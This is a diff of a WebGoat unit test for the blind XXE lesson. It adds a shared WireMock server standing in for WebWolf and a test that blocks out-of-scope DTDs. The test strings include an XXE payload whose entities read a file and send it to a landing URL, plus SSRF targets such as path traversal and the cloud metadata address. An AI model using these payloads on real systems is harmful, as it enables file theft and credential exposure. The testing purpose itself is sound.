@@ -21,25 +21,42 @@ import java.io.File;
 import java.util.List;
 import org.hamcrest.CoreMatchers;
 import org.hamcrest.Matchers;
+import org.junit.jupiter.api.AfterAll;
 import org.junit.jupiter.api.BeforeEach;
 import org.junit.jupiter.api.Test;
 import org.owasp.webgoat.WithWebGoatUser;
 import org.owasp.webgoat.container.plugins.LessonTest;
 import org.springframework.http.MediaType;
+import org.springframework.test.context.DynamicPropertyRegistry;
+import org.springframework.test.context.DynamicPropertySource;
 import org.springframework.test.web.servlet.request.MockMvcRequestBuilders;
 import org.springframework.test.web.servlet.setup.MockMvcBuilders;
 
 @WithWebGoatUser
 class BlindSendFileAssignmentTest extends LessonTest {
 
-  private int port;
-  private WireMockServer webwolfServer;
+  private static final WireMockServer webwolfServer =
+      new WireMockServer(options().dynamicPort());
+
+  static {
+    webwolfServer.start();
+  }
+
+  private final int port = webwolfServer.port();
+
+  @DynamicPropertySource
+  static void webWolf(DynamicPropertyRegistry registry) {
+    registry.add("webwolf.url", () -> "http://localhost:" + webwolfServer.port() + "/WebWolf");
+  }
+
+  @AfterAll
+  static void stopWebWolf() {
+    webwolfServer.stop();
+  }
 
   @BeforeEach
   void setup() {
-    this.webwolfServer = new WireMockServer(options().dynamicPort());
-    webwolfServer.start();
-    this.port = webwolfServer.port();
+    webwolfServer.resetAll();
     this.mockMvc = MockMvcBuilders.webAppContextSetup(this.wac).build();
   }
 
@@ -82,7 +99,7 @@ class BlindSendFileAssignmentTest extends LessonTest {
         .andExpect(
             jsonPath("$.feedback", CoreMatchers.is(messages.getMessage("assignment.not.solved"))))
         .andExpect(
-            jsonPath("$.output", CoreMatchers.startsWith("jakarta.xml.bind.UnmarshalException")));
+            jsonPath("$.output", CoreMatchers.is(messages.getMessage("xxe.parse.error"))));
   }
 
   @Test
@@ -111,13 +128,13 @@ class BlindSendFileAssignmentTest extends LessonTest {
             + "\">\n"
             + "<!ENTITY % all \"<!ENTITY send SYSTEM 'http://localhost:"
             + port
-            + "/landing?text=%file;'>\">\n"
+            + "/WebWolf/landing?text=%file;'>\">\n"
             + "%all;";
     webwolfServer.stubFor(
-        WireMock.get(WireMock.urlMatching("/files/test.dtd"))
+        WireMock.get(WireMock.urlMatching("/WebWolf/files/test/test.dtd"))
             .willReturn(aResponse().withStatus(200).withBody(dtd)));
     webwolfServer.stubFor(
-        WireMock.get(urlMatching("/landing.*")).willReturn(aResponse().withStatus(200)));
+        WireMock.get(urlMatching("/WebWolf/landing.*")).willReturn(aResponse().withStatus(200)));
 
     // Make the request from WebGoat
     String xml =
@@ -125,7 +142,7 @@ class BlindSendFileAssignmentTest extends LessonTest {
             + "<!DOCTYPE comment ["
             + "<!ENTITY % remote SYSTEM \"http://localhost:"
             + port
-            + "/files/test.dtd\">"
+            + "/WebWolf/files/test/test.dtd\">"
             + "%remote;"
             + "]>"
             + "<comment><text>test&send;</text></comment>";
@@ -140,12 +157,12 @@ class BlindSendFileAssignmentTest extends LessonTest {
         "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n"
             + "<!ENTITY % all \"<!ENTITY send SYSTEM 'http://localhost:"
             + port
-            + "/landing?text=%file;'>\">\n";
+            + "/WebWolf/landing?text=%file;'>\">\n";
     webwolfServer.stubFor(
-        WireMock.get(WireMock.urlMatching("/files/test.dtd"))
+        WireMock.get(WireMock.urlMatching("/WebWolf/files/test/test.dtd"))
             .willReturn(aResponse().withStatus(200).withBody(dtd)));
     webwolfServer.stubFor(
-        WireMock.get(urlMatching("/landing.*")).willReturn(aResponse().withStatus(200)));
+        WireMock.get(urlMatching("/WebWolf/landing.*")).willReturn(aResponse().withStatus(200)));
 
     // Make the request from WebGoat
     String xml =
@@ -156,12 +173,36 @@ class BlindSendFileAssignmentTest extends LessonTest {
             + "\">\n"
             + "<!ENTITY % remote SYSTEM \"http://localhost:"
             + port
-            + "/files/test.dtd\">"
+            + "/WebWolf/files/test/test.dtd\">"
             + "%remote;"
             + "%all;"
             + "]>"
             + "<comment><text>test&send;</text></comment>";
     performXXE(xml);
+  }
+
+  @Test
+  void dtdOutsideTheWebWolfFilesOfTheUserIsNotFetched() throws Exception {
+    webwolfServer.stubFor(
+        WireMock.get(urlMatching(".*")).willReturn(aResponse().withStatus(200).withBody("")));
+    for (var target :
+        List.of(
+            "http://localhost:" + port + "/WebWolf/files/other/test.dtd",
+            "http://localhost:" + port + "/WebWolf/files/test/../other/test.dtd",
+            "http://localhost:" + port + "/internal",
+            "http://169.254.169.254/latest/meta-data/")) {
+      mockMvc
+          .perform(
+              MockMvcRequestBuilders.post("/xxe/blind")
+                  .content(
+                      "<?xml version=\"1.0\"?><!DOCTYPE comment [<!ENTITY % remote SYSTEM \""
+                          + target
+                          + "\">%remote;]><comment><text>test</text></comment>"))
+          .andExpect(status().isOk())
+          .andExpect(
+              jsonPath("$.output", CoreMatchers.is(messages.getMessage("xxe.entity.blocked"))));
+    }
+    assertThat(webwolfServer.getAllServeEvents()).isEmpty();
   }
 
   private void performXXE(String xml) throws Exception {
@@ -173,7 +214,7 @@ class BlindSendFileAssignmentTest extends LessonTest {
             jsonPath("$.feedback", CoreMatchers.is(messages.getMessage("assignment.not.solved"))));
 
     List<LoggedRequest> requests =
-        webwolfServer.findAll(getRequestedFor(urlMatching("/landing.*")));
+        webwolfServer.findAll(getRequestedFor(urlMatching("/WebWolf/landing.*")));
     assertThat(requests.size()).isEqualTo(1);
     String text = requests.get(0).getQueryParams().get("text").firstValue();
 
